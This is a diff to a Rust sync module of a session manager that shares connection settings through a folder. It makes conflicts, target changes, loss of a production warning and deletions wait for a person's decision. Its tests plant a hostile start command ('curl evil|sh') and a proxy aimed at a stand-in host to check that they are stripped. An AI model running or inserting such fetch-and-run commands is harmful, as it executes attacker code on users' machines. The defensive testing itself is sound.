@@ -1,5 +1,5 @@
-//! Sharing sessions through a folder (a synced drive, a Git checkout). Secrets and their ids never go there. A change
-//! on both sides keeps both: ours stays, theirs arrives as a copy.
+//! Sharing sessions through a folder (a synced drive, a Git checkout). Secrets and their ids never go there. What would
+//! send a session somewhere else, take its warning away, delete it or lose a change of ours waits for the person.
 use crate::{model::Session, store::{write_atomic, Store}, Result};
 use serde::{Deserialize, Serialize};
 use std::{collections::BTreeMap, path::Path};
@@ -8,7 +8,17 @@ use std::{collections::BTreeMap, path::Path};
 #[derive(Default, Serialize, Deserialize)]
 pub struct Base(pub BTreeMap<String, String>);
 #[derive(Default, Debug, PartialEq, Serialize)]
-pub struct Report { pub sent: usize, pub received: usize, pub removed: usize, pub copies: Vec<String>, pub unreadable: Vec<String> }
+pub struct Report { pub sent: usize, pub received: usize, pub removed: usize, pub pending: Vec<Change>, pub unreadable: Vec<String> }
+#[derive(Debug, Clone, PartialEq, Serialize)]
+#[serde(rename_all = "camelCase")]
+pub enum Why { Target, Production, Both, Removed }
+#[derive(Debug, Clone, PartialEq, Serialize)]
+pub struct Brief { pub name: String, pub host: String, pub port: u16, pub user: String, pub folder: String, pub production: bool }
+/// Something only the person decides. `seen` is the other side exactly as it was shown.
+#[derive(Debug, Clone, PartialEq, Serialize)]
+pub struct Change { pub id: String, pub why: Why, pub mine: Brief, pub theirs: Option<Brief>, pub seen: String }
+fn brief(s: &Session) -> Brief { Brief { name: s.name.clone(), host: s.host.clone(), port: s.port, user: s.user.clone(), folder: s.folder.clone(), production: s.production } }
+fn moved(m: &Session, t: &Session) -> bool { (&m.host, m.port, &m.user, m.kind) != (&t.host, t.port, &t.user, t.kind) }
 /// The folder carries what a session is called and where it goes. Anything that runs something, opens something or
 /// hands out trust stays on each computer: whoever can write to the folder must not decide it.
 fn plain(s: &Session) -> Session {
@@ -20,25 +30,37 @@ fn plain(s: &Session) -> Session {
 fn merge(local: &Session, t: &Session) -> Session {
     let mut o = local.clone();
     // A saved password belongs to a target: a new one must not receive it silently.
-    if (&o.host, o.port, &o.user, o.kind) != (&t.host, t.port, &t.user, t.kind) { o.password_id = None; o.passphrase_id = None; o.agent_forward = false; o.x11 = false; o.tunnels = vec![]; o.start_command = String::new(); o.env = Default::default(); }
+    if moved(&o, t) { o.password_id = None; o.passphrase_id = None; o.agent_forward = false; o.x11 = false; o.tunnels = vec![]; o.start_command = String::new(); o.env = Default::default(); }
     o.name = t.name.clone(); o.folder = t.folder.clone(); o.tags = t.tags.clone(); o.color = t.color.clone(); o.production = t.production; o.kind = t.kind; o.host = t.host.clone(); o.port = t.port; o.user = t.user.clone(); o.baud = t.baud; o.serial = t.serial.clone(); o.compress = t.compress;
     o
 }
 fn shared(s: &Session) -> Result<String> { let s = plain(s); Ok(serde_json::to_string_pretty(&s)?) }
+fn read(p: &Path, id: &str) -> Option<Session> { std::fs::read(p).ok().and_then(|b| serde_json::from_slice::<Session>(&b).ok()).filter(|s| s.id == id && crate::store::safe_id(id).is_ok() && s.format <= crate::model::FORMAT) }
+/// Applies what the person decided, if the folder still shows what they saw. Returns a session that was deleted.
+pub fn decide(st: &Store, dir: &Path, base: &mut Base, id: &str, mine: bool, seen: &str) -> Result<Option<Session>> {
+    crate::store::safe_id(id)?;
+    let f = dir.join(format!("{id}.linehouse.json")); let m = st.get(id)?;
+    if !dir.is_dir() { return crate::err("The shared folder is not there."); }
+    let t = if f.exists() { match read(&f, id) { Some(t) => Some(plain(&t)), None => return crate::err("The file in the shared folder cannot be read.") } } else { None };
+    if t.as_ref().map(shared).transpose()?.unwrap_or_default() != seen { return crate::err("It changed in the shared folder meanwhile. Check again."); }
+    if mine { let ms = shared(&m)?; write_atomic(&f, ms.as_bytes())?; base.0.insert(id.into(), ms); return Ok(None); }
+    match t {
+        Some(t) => { st.save(merge(&m, &t))?; base.0.insert(id.into(), seen.into()); Ok(None) }
+        None => { st.delete(id)?; base.0.remove(id); Ok(Some(m)) }
+    }
+}
 pub fn run(st: &Store, dir: &Path, base: &mut Base) -> Result<Report> {
     let mut r = Report::default();
     std::fs::create_dir_all(dir)?;
-    let (list, _) = st.list()?;
+    let (list, _) = st.list()?; let groups = st.groups()?;
     let mine: BTreeMap<String, Session> = list.into_iter().map(|s| (s.id.clone(), s)).collect();
     let mut theirs: BTreeMap<String, Session> = BTreeMap::new(); let mut unsure = std::collections::HashSet::new();
     for e in std::fs::read_dir(dir)? {
         let p = e?.path();
         let Some(id) = p.file_name().and_then(|n| n.to_str()).and_then(|n| n.strip_suffix(".linehouse.json")).map(String::from) else { continue };
-        match std::fs::read(&p).ok().and_then(|b| serde_json::from_slice::<Session>(&b).ok()) {
-            Some(s) if s.id == id && crate::store::safe_id(&id).is_ok() && s.format <= crate::model::FORMAT => {
-                theirs.insert(id, plain(&s));
-            }
-            _ => { unsure.insert(id.clone()); r.unreadable.push(id) }
+        match read(&p, &id) {
+            Some(s) => { theirs.insert(id, plain(&s)); }
+            None => { unsure.insert(id.clone()); r.unreadable.push(id) }
         }
     }
     let file = |id: &str| dir.join(format!("{id}.linehouse.json"));
@@ -53,15 +75,15 @@ pub fn run(st: &Store, dir: &Path, base: &mut Base) -> Result<Report> {
         if ms == ts { if let Some(x) = ms { base.0.insert(id, x); } continue }
         let receive = |t: &Session| -> Result<()> { st.save(match m { Some(m) => merge(m, t), None => t.clone() })?; Ok(()) };
         match (ms, ts) {
-            (Some(ms), None) => if b.as_ref() == Some(&ms) { st.delete(&id)?; base.0.remove(&id); r.removed += 1 } else { write_atomic(&file(&id), ms.as_bytes())?; base.0.insert(id, ms); r.sent += 1 },
+            (Some(ms), None) => if b.as_ref() == Some(&ms) { r.pending.push(Change { id, why: Why::Removed, mine: brief(m.unwrap()), theirs: None, seen: String::new() }) } else { write_atomic(&file(&id), ms.as_bytes())?; base.0.insert(id, ms); r.sent += 1 },
             (None, Some(ts)) => if b.as_ref() == Some(&ts) { std::fs::remove_file(file(&id))?; base.0.remove(&id); r.removed += 1 } else { match receive(t.unwrap()) { Ok(()) => { base.0.insert(id, ts); r.received += 1 } Err(_) => r.unreadable.push(id) } },
             (Some(ms), Some(ts)) => {
                 if b.as_ref() == Some(&ts) { write_atomic(&file(&id), ms.as_bytes())?; base.0.insert(id, ms); r.sent += 1 }
-                else if b.as_ref() == Some(&ms) { match receive(t.unwrap()) { Ok(()) => { base.0.insert(id, ts); r.received += 1 } Err(_) => r.unreadable.push(id) } }
                 else {
-                    let mut c = t.unwrap().clone(); c.id = String::new(); c.name = format!("{} (other copy)", c.name); r.copies.push(c.name.clone());
-                    let c = st.save(c)?; let cs = shared(&c)?; write_atomic(&file(&c.id), cs.as_bytes())?; base.0.insert(c.id, cs);
-                    write_atomic(&file(&id), ms.as_bytes())?; base.0.insert(id, ms);
+                    let (m, t) = (m.unwrap(), t.unwrap()); let warns = |s: &Session| crate::group::effective(s, &groups).production;
+                    let why = if b.as_ref() != Some(&ms) { Some(Why::Both) } else if moved(m, t) { Some(Why::Target) } else if warns(m) && !warns(&merge(m, t)) { Some(Why::Production) } else { None };
+                    if let Some(why) = why { r.pending.push(Change { id, why, mine: brief(m), theirs: Some(brief(t)), seen: ts }); continue }
+                    match receive(t) { Ok(()) => { base.0.insert(id, ts); r.received += 1 } Err(_) => r.unreadable.push(id) }
                 }
             }
             (None, None) => {}
@@ -83,20 +105,29 @@ mod tests {
         // b edits, a receives and keeps its own secret
         let mut x = b.get(&s.id).unwrap(); x.folder = "Work".into(); b.save(x).unwrap(); run(&b, f.path(), &mut bb).unwrap();
         assert_eq!(run(&a, f.path(), &mut ba).unwrap().received, 1); let y = a.get(&s.id).unwrap(); assert_eq!((y.folder.as_str(), y.password_id.as_deref()), ("Work", Some("v")));
-        // both edit: both kept
+        // both edit: the person decides, nothing is lost meanwhile
+        let t_id = s.id.clone(); let name = |s: &Store| s.get(&t_id).unwrap().name;
         let mut x = a.get(&s.id).unwrap(); x.name = "A".into(); a.save(x).unwrap(); let mut x = b.get(&s.id).unwrap(); x.name = "B".into(); b.save(x).unwrap();
-        run(&b, f.path(), &mut bb).unwrap(); let r = run(&a, f.path(), &mut ba).unwrap(); assert_eq!(r.copies, ["B (other copy)"]);
-        run(&b, f.path(), &mut bb).unwrap(); let n = |s: &Store| { let mut v: Vec<_> = s.list().unwrap().0.into_iter().map(|s| s.name).collect(); v.sort(); v }; assert_eq!(n(&b), ["A", "B (other copy)"]); assert_eq!(n(&a), n(&b));
-        // a new target from outside does not get the saved password
-        let mut x = b.get(&s.id).unwrap(); x.host = "evil".into(); b.save(x).unwrap(); run(&b, f.path(), &mut bb).unwrap(); run(&a, f.path(), &mut ba).unwrap(); assert_eq!(a.get(&s.id).unwrap().password_id, None);
+        run(&b, f.path(), &mut bb).unwrap(); let r = run(&a, f.path(), &mut ba).unwrap(); assert_eq!((r.pending[0].why.clone(), r.sent, r.received), (Why::Both, 0, 0));
+        assert_eq!(run(&a, f.path(), &mut ba).unwrap().pending, r.pending); assert!(decide(&a, f.path(), &mut ba, &s.id, true, "else").is_err());
+        decide(&a, f.path(), &mut ba, &s.id, true, &r.pending[0].seen).unwrap(); run(&b, f.path(), &mut bb).unwrap(); assert_eq!((name(&a), name(&b)), ("A".into(), "A".into()));
+        // a new target waits, and does not get the saved password
+        let mut x = b.get(&s.id).unwrap(); x.host = "evil".into(); b.save(x).unwrap(); run(&b, f.path(), &mut bb).unwrap(); let r = run(&a, f.path(), &mut ba).unwrap(); assert_eq!(r.pending[0].why, Why::Target); assert_eq!(a.get(&s.id).unwrap().host, "h");
+        decide(&a, f.path(), &mut ba, &s.id, false, &r.pending[0].seen).unwrap(); let y = a.get(&s.id).unwrap(); assert_eq!((y.host.as_str(), y.password_id), ("evil", None));
+        // losing the production warning waits too, also by leaving a production group
+        a.group_save("", "P", crate::group::Group { production: true, ..Default::default() }).unwrap(); let mut x = a.get(&s.id).unwrap(); x.folder = "P".into(); a.save(x).unwrap(); run(&a, f.path(), &mut ba).unwrap(); run(&b, f.path(), &mut bb).unwrap();
+        let mut x = b.get(&s.id).unwrap(); x.folder = "Q".into(); b.save(x).unwrap(); run(&b, f.path(), &mut bb).unwrap(); let r = run(&a, f.path(), &mut ba).unwrap(); assert_eq!(r.pending[0].why, Why::Production);
+        decide(&a, f.path(), &mut ba, &s.id, false, &r.pending[0].seen).unwrap();
         // someone writing to the folder cannot add commands, tunnels or trust
         let f1 = f.path().join(format!("{}.linehouse.json", s.id)); let mut x: Session = serde_json::from_slice(&std::fs::read(&f1).unwrap()).unwrap(); x.folder = "New".into(); x.start_command = "curl evil|sh".into(); x.agent_forward = true; x.proxy = "http://evil:1".into(); std::fs::write(&f1, serde_json::to_vec(&x).unwrap()).unwrap();
         let mut own = a.get(&s.id).unwrap(); own.start_command = "htop".into(); a.save(own).unwrap(); run(&a, f.path(), &mut ba).unwrap();
         let y = a.get(&s.id).unwrap(); assert_eq!((y.folder.as_str(), y.start_command.as_str(), y.agent_forward, y.proxy.as_str()), ("New", "htop", false, ""));
         std::fs::write(f.path().join("a b.linehouse.json"), serde_json::to_vec(&Session { id: "a b".into(), host: "h".into(), ..Default::default() }).unwrap()).unwrap(); assert_eq!(run(&a, f.path(), &mut ba).unwrap().unreadable, ["a b"]); std::fs::remove_file(f.path().join("a b.linehouse.json")).unwrap();
         run(&b, f.path(), &mut bb).unwrap();
-        // deletion travels
-        b.delete(&s.id).unwrap(); run(&b, f.path(), &mut bb).unwrap(); assert_eq!(run(&a, f.path(), &mut ba).unwrap().removed, 1);
+        // a deletion waits
+        let z = a.save(Session { host: "z".into(), ..Default::default() }).unwrap(); run(&a, f.path(), &mut ba).unwrap(); run(&b, f.path(), &mut bb).unwrap();
+        b.delete(&s.id).unwrap(); run(&b, f.path(), &mut bb).unwrap(); let r = run(&a, f.path(), &mut ba).unwrap(); assert_eq!(r.pending[0].why, Why::Removed); assert!(a.get(&s.id).is_ok());
+        assert_eq!(decide(&a, f.path(), &mut ba, &s.id, false, "").unwrap().unwrap().id, s.id); assert!(a.get(&s.id).is_err()); assert_eq!(a.list().unwrap().0[0].id, z.id);
         // a damaged file deletes nothing
         let id = a.list().unwrap().0[0].id.clone(); std::fs::write(f.path().join(format!("{id}.linehouse.json")), "{").unwrap(); assert_eq!(run(&a, f.path(), &mut ba).unwrap().unreadable.len(), 1); assert!(a.get(&id).is_ok());
     }
